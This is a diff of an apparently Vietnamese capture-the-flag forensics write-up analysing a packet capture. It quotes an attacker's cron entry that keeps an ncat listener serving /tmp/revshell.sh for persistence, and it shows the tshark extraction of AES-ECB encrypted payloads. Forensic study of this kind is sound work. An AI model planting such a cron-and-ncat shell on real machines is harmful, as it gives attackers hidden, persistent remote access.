@@ -24,7 +24,7 @@ Vì `KEY="$(printf "helloguysitsmehorsehorse" | md5sum | awk '{print $1}')"` (d�
 <img width="959" height="819" alt="image" src="https://github.com/user-attachments/assets/61437401-986e-4e0c-a55f-62cb5574d407" />
 
 Tại TCP stream 2, `* * * * * /usr/bin/chmod +x /tmp/revshell.sh && /usr/bin/ncat -k -l 9999 -e /tmp/revshell.sh > /dev/null 2>&1`, attacker thực thi lệnh
-trên để duy trì sự kết nối với máy nạn nhân.
+trên để duy trì sự kết nối với máy nạn nhân một cách lén lút, âm thầm.
 
 Một số gói tin dưới có dấu hiệu của RCE (remote control execute), chứa payloads.
 
@@ -32,7 +32,7 @@ Một số gói tin dưới có dấu hiệu của RCE (remote control execute),
 
 Chú ý đến TCP stream 9, xem attacker đã RCE lệnh gì
 
-Sử dụng tshark để capture payload tại mỗi TCP stream đã bị mã hóa, cùng với script để giải mã payload với thuật toán AES-ECB
+Sử dụng `tshark` để capture payload tại mỗi TCP stream đã bị mã hóa, cùng với script để giải mã payload với thuật toán AES-ECB
 ```
 $ tshark -r capture.pcapng -Y "tcp.stream == 9 && ip.src == 10.0.2.2 && frame.number >= 66 && tcp.len > 0" -T fields -e tcp.payload | tr -d '[:space:]:' | paste -sd '' > data2.txt
 ```
